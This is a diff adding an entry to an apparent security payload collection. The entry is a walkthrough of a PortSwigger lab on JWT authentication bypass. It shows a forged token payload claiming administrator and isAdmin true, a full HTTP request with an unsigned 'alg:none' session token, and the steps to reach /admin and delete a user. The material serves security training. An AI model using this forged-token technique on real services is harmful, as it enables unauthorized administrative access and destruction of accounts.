@@ -1,0 +1,18 @@
+id: wsa/jwt/lab-02.md
+title: 'Lab: JWT authentication bypass via flawed signature verification'
+category: Payloads
+tool: null
+vuln_class: Jwt
+tags:
+- wsa
+- jwt
+source_repo: Web-Security-Academy-Series
+source_path: jwt/lab-02.md
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/jwt/lab-02.md
+source_license: GPL-3.0-or-later
+upstream_hash: 1561153c65ad9bc95ea76617fc52da495e944fef4f9ed224363cdd2ad6f02b81
+ingest_hash: 2613202c1d3eac56c52b10bd566a0dc7a647e1b72ef03b944172f6081a4f49ec
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# [Lab: JWT authentication bypass via flawed signature verification](https://portswigger.net/web-security/jwt/lab-jwt-authentication-bypass-via-flawed-signature-verification)\n\n- This lab uses a JWT-based mechanism for handling sessions. \n- The server is insecurely configured to accept unsigned JWTs.\n- To solve the lab, modify your session token to gain access to the admin panel at\n\t`/admin`,\n- then delete the user `carlos`.\n\n- You can log in to your own account using the following credentials:\n\t`wiener:peter`\n---\n\n</br>\n\n- ####  Edit the Payload data value for the user\nchange from wiener to administrator, and set isAdmin to true in the Inspector tab\n```json\n {\"iss\":\"portswigger\",\"exp\":1711053534,\"sub\":\"administrator\",\"isAdmin\": true}\n```\n</br>\n\n- #### Delete the Signature part of the JWT in the repeater\nbut leave the period that separated the Payload from the signature\nAnd change the request to `GET /admin` \n\n```http\nGET /admin HTTP/2\nHost: web-security-academy.net\nCookie: session=eyJraWQiOiJjYjExODE5NS00OGNhLTQ4YWItOWQ4Mi04Nzk2ZGU1NDkxNTMiLCJhbGciOiJub25lIn0.eyJpc3MiOiJwb3J0c3dpZ2dlciIsImV4cCI6MTcxMTA1MzUzNCwic3ViIjoiYWRtaW5pc3RyYXRvciIsImlzQWRtaW4iOiB0cnVlfQ.\n```\n</br>\n\n- #### This lands you in the administrators panel, and from there, you can search for carlos in the response HTML to find\n\n    `<a href=\"/admin/delete?username=carlos\">`\n- #### Then change the request to `GET /admin/delete?username=carlos `\n- #### Lab solved!\n\n</br>\n\nReminder\n### JWT Anatomy\n\n```jwt\n\nHEADER:ALGORITHM & TOKEN TYPE\n{\n  \"alg\": \"HS256\",\n  \"typ\": \"JWT\"\n}\n\nPAYLOAD:DATA\n{\n  \"sub\": \"1234567890\",\n  \"name\": \"John Doe\",\n  \"iat\": 1516239022\n}\n\nSIGNATURE Verification\n\nHMACSHA256(\n  base64UrlEncode(header) + \".\" +\n  base64UrlEncode(payload),\n  \n) secret base64 encoded\n\n```"
